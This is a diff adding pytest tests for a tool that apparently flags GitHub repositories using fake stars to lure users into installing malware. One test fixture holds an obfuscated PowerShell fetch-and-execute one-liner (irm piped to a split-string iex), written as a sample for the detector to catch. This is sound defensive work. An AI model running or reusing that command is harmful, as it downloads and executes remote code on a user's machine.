@@ -1,0 +1,164 @@
+import csv
+from pathlib import Path
+
+import pytest
+from conftest import LURE_PAGE, NOW, FakeClient, encode, repo_routes, stamp
+
+from starbait import classify, lure
+from starbait.classify import ANOMALY, HIGH, OK
+from starbait.github import GitHubError
+from starbait.inspect import inspect, is_known_lure
+
+ROOT = Path(__file__).resolve().parent.parent
+LURES = ROOT / "data" / "lure-repos-2026-12-29.csv"
+CONTROLS = ROOT / "data" / "controls-2026-12-29.csv"
+CLUSTER = dict(stars=661, forks=0, watchers=0, created=16, owner_created=20.6)
+
+
+def run(**kwargs):
+    deep = kwargs.pop("deep", True)
+    client = FakeClient(repo_routes(**kwargs))
+    return inspect(kwargs.get("name", "acme/tool"), client, deep=deep, now=NOW), client
+
+
+def ids(result):
+    return {s.id for s in result.signals}
+
+
+def test_popular_young_project_is_ok():
+    result, _ = run(stars=9484, forks=1426, watchers=40, created=14, owner_created=900)
+    assert result.tier == OK
+
+
+def test_cluster_shape_is_high_without_the_known_list():
+    result, _ = run(**CLUSTER)
+    assert result.tier == HIGH
+    assert ids(result) == {"near_zero_forks", "no_watchers", "fast_stars", "fresh_owner"}
+
+
+@pytest.mark.parametrize("stars,forks", [(5200, 9), (1100, 0), (40000, 150)])
+def test_low_fork_awesome_list_is_never_high(stars, forks):
+    """An established list with few forks is unusual, but that alone proves nothing."""
+    result, _ = run(stars=stars, forks=forks, watchers=60, created=1500, owner_created=3000)
+    assert result.tier == ANOMALY
+    assert ids(result) == {"near_zero_forks"}
+
+
+def test_old_owner_keeps_new_low_fork_repo_out_of_high():
+    result, _ = run(stars=900, forks=0, watchers=0, created=10, owner_created=2500)
+    assert result.tier == ANOMALY
+
+
+def test_old_project_whose_owner_was_once_new_raises_nothing():
+    result, _ = run(stars=17000, forks=2600, watchers=180, created=4000, owner_created=4000)
+    assert result.tier == OK and not result.signals
+
+
+def test_small_repository_is_ok():
+    assert run(stars=40, forks=0, watchers=0, created=3, owner_created=3)[0].tier == OK
+
+
+def test_lure_page_is_decisive_even_with_healthy_numbers():
+    result, _ = run(pages=True, page=LURE_PAGE)
+    assert result.tier == HIGH
+    detail = next(s.detail for s in result.signals if s.id == "hidden_install_link")
+    assert "lure[.]example[.]test" in detail
+    assert "https://" not in detail
+
+
+def test_lure_command_in_page_script():
+    script = "CONFIG.cmd = `(irm '${u}')|&('i'+'e'+'x')`;"
+    result, _ = run(pages=True, page="<html></html>", scripts={"app.1.js": script})
+    assert ids(result) >= {"obfuscated_command"}
+    assert result.tier == HIGH
+
+
+def test_ordinary_pages_site_is_ok():
+    page = '<meta name="viewport" content="width=device-width"><a href="https://example.com/a.zip">'
+    assert run(pages=True, page=page)[0].tier == OK
+
+
+def test_healthy_repository_costs_one_request_in_hook_mode():
+    result, client = run(deep=False)
+    assert result.tier == OK
+    assert client.calls == ["/repos/acme/tool"]
+
+
+def test_offsite_archive_from_fresh_owner_is_anomaly():
+    readme = "[Download](https://www.mediafire.com/file/x/setup.zip)"
+    result, _ = run(readme=readme, owner_created=21)
+    assert result.tier == ANOMALY
+    assert run(readme=readme)[0].tier == OK  # established owner: context only
+
+
+def test_counts_use_the_link_header():
+    facts = run()[0].facts
+    assert (facts.commits, facts.contributors, facts.releases) == (42, 1, 0)
+
+
+def test_failed_lookup_is_reported_not_hidden():
+    result, _ = run(**{"/users/acme": GitHubError("boom")}, stars=661, forks=0, watchers=0)
+    assert result.incomplete == ["owner: boom"]
+    assert result.tier == ANOMALY
+
+
+def test_renamed_repository_uses_its_current_name():
+    routes = repo_routes(name="acme/new")
+    routes["/repos/acme/old"] = routes["/repos/acme/new"]
+    assert inspect("acme/old", FakeClient(routes), now=NOW).facts.repo == "acme/new"
+
+
+def test_decode_link_rejects_ordinary_number_lists():
+    assert lure.decode_link(f'<meta content="{encode("https://a.test/b")}">') == "https://a.test/b"
+    assert lure.decode_link('<meta content="1,2,3,4,5,6,7,8,9,10,11,12">') is None
+    assert lure.decode_link(f'<meta content="{encode("just a sentence here")}">') is None
+
+
+def test_campaign_hosts_are_stored_defanged_and_still_match():
+    for host in lure.CAMPAIGN_HOSTS:
+        assert "[.]" in host
+        assert lure.page_findings("x " + host.replace("[.]", ".") + " y")[0].id == "campaign_host"
+
+
+def _facts(row):
+    return classify.Facts(
+        repo=row["repo"],
+        stars=int(row["stars"]),
+        forks=int(row["forks"]),
+        watchers=int(row["watchers"]),
+        created_at=classify.parse_time(row["repo_created_at"]),
+        owner_created_at=classify.parse_time(row["owner_created_at"]),
+    )
+
+
+def _tiers(path):
+    with path.open(encoding="utf-8") as handle:
+        return [
+            (row, classify.tier(classify.signals(_facts(row), NOW)))
+            for row in csv.DictReader(handle)
+        ]
+
+
+def test_every_lure_repository_is_high_on_statistics_alone():
+    tiers = _tiers(LURES)
+    assert len(tiers) == 1538
+    assert {t for _, t in tiers} == {HIGH}
+
+
+def test_false_positive_rate_on_controls():
+    tiers = _tiers(CONTROLS)
+    established = [t for row, t in tiers if row["stratum"] != "new_500plus"]
+    assert len(established) == 798 and HIGH not in established
+    assert sum(t == HIGH for _, t in tiers) == 4
+    assert sum(t == ANOMALY for _, t in tiers) == 32
+
+
+def test_known_list_matches_the_dataset():
+    with LURES.open(encoding="utf-8") as handle:
+        names = [row["repo"] for row in csv.DictReader(handle)]
+    assert all(is_known_lure(n) and is_known_lure(n.upper()) for n in names)
+    assert not is_known_lure("astral-sh/uv")
+
+
+def test_stamp_helper_is_utc():
+    assert classify.parse_time(stamp(0)) == NOW
